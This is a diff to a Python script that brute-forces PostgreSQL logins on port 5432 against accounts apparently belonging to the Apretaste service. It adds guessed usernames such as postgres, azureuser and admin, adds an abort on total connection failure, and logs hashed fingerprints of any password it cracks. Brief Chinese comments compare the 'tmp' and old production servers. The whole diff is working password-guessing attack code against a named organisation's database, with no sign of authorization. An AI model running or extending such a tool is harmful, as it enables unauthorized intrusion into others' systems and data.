@@ -10,7 +10,7 @@ PORT=5432
 DB=os.environ.get('PGDB','postgres')  # 2026-12-31: tmp 服务器上的库名与旧 prod 不同（旧 prod dbname=apretaste）；先连必然存在的 postgres 库，避免 'database does not exist' 被误判 MISS
 DB_FALLBACK=['apretaste','postgres']
 MAIN_USER='apretaste'
-SMALL_USERS=['apretaste_user','apretaste_app','apretaste_usr','apretaste-user','core4admin','pgadmin','dbadmin','apretaste-db-tmp','apretaste_db','apretastedb','salvipascual','apretaste.org']
+SMALL_USERS=['apretaste_user','apretaste_app','apretaste_usr','apretaste-user','core4admin','pgadmin','dbadmin','apretaste-db-tmp','apretaste_db','apretastedb','salvipascual','apretaste.org'] + ['postgres','azureuser','apretasteadmin','admin','bi_reporting','core4','salvi','pgadmin4']  # 2027-01-01: 19 用户 + pgadmin4 = 20
 
 def log(*a):
     print(*a, flush=True)
@@ -151,6 +151,7 @@ def main():
     t_all=time.time()
     hit=None; phases=[]
     res_obj={}
+    dead=False
     if only in ('small','both'):
         for u in SMALL_USERS:
             r=run_phase(u, small, workers, 'small')
@@ -158,13 +159,15 @@ def main():
             log(f'phase small user={u} done={r["done"]} errs={r["errs"]} aborted={r["aborted"]} elapsed={r["elapsed"]} hit={bool(r.get("hit"))}')
             if r.get('hit'):
                 hit=r['hit']; break
-    if hit is None and only in ('main','both'):
+            if r.get('aborted') and r['done']>0 and r['errs']==r['done']:
+                dead=True; log(f'ABORT_ALL connectivity failure on user={u} (all {r["done"]} attempts ERR)'); break
+    if hit is None and not dead and only in ('main','both'):
         cands=full[start:start+maxn] if maxn>0 else full[start:]
         r=run_phase(MAIN_USER, cands, workers, 'main')
         phases.append({'phase':'main','user':MAIN_USER,**{k:v for k,v in r.items() if k!='hit'},'hit':bool(r.get('hit'))})
         log(f'phase main user={MAIN_USER} done={r["done"]} errs={r["errs"]} aborted={r["aborted"]} elapsed={r["elapsed"]} hit={bool(r.get("hit"))}')
         if r.get('hit'): hit=r['hit']
-    res_obj={'hit':None,'phases':phases,'elapsed_total':round(time.time()-t_all,1),'workers':workers,'start':start,'max':maxn,'only':only}
+    res_obj={'hit':None,'phases':phases,'elapsed_total':round(time.time()-t_all,1),'workers':workers,'start':start,'max':maxn,'only':only,'net_dead':dead}
     if hit:
         h=hit; pw=h['pw']
         log(f'HIT user={h["user"]} idx={h["idx"]} pwmd5_6={h6(pw)} pwsha256_16={h8(pw)} pwlen={len(pw)} info={h.get("info")}')
